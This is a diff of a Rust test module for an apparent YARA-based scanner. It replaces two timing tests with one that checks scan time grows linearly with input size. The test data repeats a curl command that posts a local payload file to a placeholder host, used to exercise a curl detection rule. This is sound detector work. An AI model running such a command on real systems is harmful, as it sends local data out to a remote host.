@@ -2244,38 +2244,27 @@ mod tests {
         assert!(scan_timeout(100_000_000_000) <= Duration::from_secs(30));
     }
 
+    /// A dense curl page costs time in proportion to its size, not its square
+    /// (MIK-9712): the ratio of two scans is compared, so the host's speed (a
+    /// debug build is slow) does not decide the result.
     #[test]
-    fn a_dense_curl_page_scans_in_bounded_time() {
-        let page = "curl https://x.invalid -d @payload.json\n".repeat(10_000);
-        let started = Instant::now();
-        YaraEngine::default().scan(page.as_bytes()).unwrap();
-        assert!(
-            started.elapsed() < Duration::from_secs(10),
-            "{:?}",
-            started.elapsed()
-        );
-    }
-
-    /// Names the string of the curl rule that costs the time when a dense page
-    /// is slow: each string is compiled alone, its time on the page recorded.
-    #[test]
-    fn no_single_curl_string_is_slow_on_a_dense_page() {
-        let page = "curl https://x.invalid -d @payload.json\n".repeat(10_000);
-        let rules = rule_texts();
-        let curl = rules.iter().find(|rule| rule.name == CURL).unwrap();
-        let mut slow = Vec::new();
-        for (id, def) in &curl.strings {
-            let source =
-                format!("rule probe {{ strings: ${id} = {def} condition: ${id} or true }}");
-            let engine = YaraEngine::new(&source).unwrap();
+    fn a_dense_curl_page_scans_in_time_linear_to_its_size() {
+        let engine = YaraEngine::default();
+        let time_of = |lines: usize| {
+            let page = "curl https://x.invalid -d @payload.json\n".repeat(lines);
             let started = Instant::now();
-            let report = engine.scan_within(page.as_bytes(), Duration::from_secs(60));
-            let took = started.elapsed();
-            if report.is_err() || took > Duration::from_secs(1) {
-                slow.push(format!("{id}: {took:?}"));
-            }
-        }
-        assert!(slow.is_empty(), "slow strings: {slow:?}");
+            engine
+                .scan_within(page.as_bytes(), TEST_SCAN_LIMIT)
+                .unwrap();
+            started.elapsed()
+        };
+        let _warm = time_of(500);
+        let (small, large) = (time_of(4_000), time_of(16_000));
+        // Linear is 4x; a quadratic join is 16x.
+        assert!(
+            large < small * 9,
+            "4,000 lines took {small:?}, 16,000 took {large:?}"
+        );
     }
 
     #[test]
